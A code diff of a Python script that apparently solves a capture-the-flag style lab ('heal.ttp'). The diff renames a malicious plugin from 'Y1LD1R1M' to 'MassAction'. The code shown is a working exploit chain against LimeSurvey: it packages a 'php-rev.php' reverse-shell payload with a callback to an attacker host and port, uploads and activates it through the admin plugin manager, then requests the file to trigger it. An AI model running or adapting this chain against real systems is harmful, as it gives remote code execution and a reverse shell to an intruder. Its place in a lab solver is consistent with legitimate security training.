@@ -22,7 +22,7 @@ import requests
 ROOT = Path(__file__).resolve().parents[3]
 FLAGS = json.loads((ROOT / "labs/heal/flags/releases/0.1.0.json").read_text(encoding="utf-8"))["flags"]
 WORDLIST = Path(__file__).with_name("wordlist.txt")
-FIXTURE = Path(__file__).with_name("fixtures") / "Y1LD1R1M"
+FIXTURE = Path(__file__).with_name("fixtures") / "MassAction"
 
 WEB = "http://heal.ttp"
 API = "http://api.heal.ttp"
@@ -382,7 +382,7 @@ def main() -> None:
         "__CALLBACK_URL__",
         f"http://{callback_gateway}:{callback_port}/",
     )
-    plugin_zip = Path(tempfile.gettempdir()) / "Y1LD1R1M.zip"
+    plugin_zip = Path(tempfile.gettempdir()) / "MassAction.zip"
     with zipfile.ZipFile(plugin_zip, "w", zipfile.ZIP_DEFLATED) as archive:
         archive.write(FIXTURE / "config.xml", "config.xml")
         archive.writestr("php-rev.php", php_payload)
@@ -397,7 +397,7 @@ def main() -> None:
                 "lid": "$lid",
                 "action": "templateupload",
             },
-            files={"the_file": ("Y1LD1R1M.zip", plugin_file, "application/zip")},
+            files={"the_file": ("MassAction.zip", plugin_file, "application/zip")},
             allow_redirects=True,
             timeout=60,
         )
@@ -407,7 +407,7 @@ def main() -> None:
         SURVEY + "/index.php/admin/pluginmanager?sa=uploadConfirm",
         timeout=30,
     )
-    require("Y1LD1R1M" in confirm.text, "LimeSurvey did not parse the original plugin metadata")
+    require("MassAction" in confirm.text, "LimeSurvey did not parse the original plugin metadata")
 
     install_action = SURVEY + "/index.php/admin/pluginmanager?sa=installUploadedPlugin"
     require(
@@ -428,7 +428,7 @@ def main() -> None:
     manager = survey_session.get(manager_url, timeout=30)
     plugin_id = None
     for row in manager.text.split("</tr>"):
-        if "Y1LD1R1M" not in row:
+        if "MassAction" not in row:
             continue
         for marker in ('data-id="', "data-id='"):
             position = row.find(marker)
@@ -440,7 +440,7 @@ def main() -> None:
                     break
         if plugin_id:
             break
-    require(plugin_id is not None, "Installed Y1LD1R1M plugin was not present in the PluginManager grid; install_status=" + str(install.status_code) + "; install_url=" + str(install.url) + "; manager_status=" + str(manager.status_code) + "; manager_url=" + str(manager.url))
+    require(plugin_id is not None, "Installed MassAction plugin was not present in the PluginManager grid; install_status=" + str(install.status_code) + "; install_url=" + str(install.url) + "; manager_status=" + str(manager.status_code) + "; manager_url=" + str(manager.url))
 
     activation = survey_session.post(
         SURVEY + "/index.php/admin/pluginmanager?sa=activate",
@@ -455,16 +455,16 @@ def main() -> None:
     manager = survey_session.get(manager_url, timeout=30)
     active_row = None
     for row in manager.text.split("</tr>"):
-        if "Y1LD1R1M" in row and plugin_id in row:
+        if "MassAction" in row and plugin_id in row:
             active_row = row
             break
     require(active_row is not None, "Activated plugin row disappeared from PluginManager")
     require(
         "ri-checkbox-blank-circle-fill" in active_row,
-        "LimeSurvey did not mark Y1LD1R1M as active",
+        "LimeSurvey did not mark MassAction as active",
     )
 
-    php_endpoint = SURVEY + "/upload/plugins/Y1LD1R1M/php-rev.php"
+    php_endpoint = SURVEY + "/upload/plugins/MassAction/php-rev.php"
     proof_response = requests.get(php_endpoint, timeout=30)
     require(proof_response.status_code == 200, "Installed PHP file was not directly reachable")
     deadline = time.monotonic() + 20
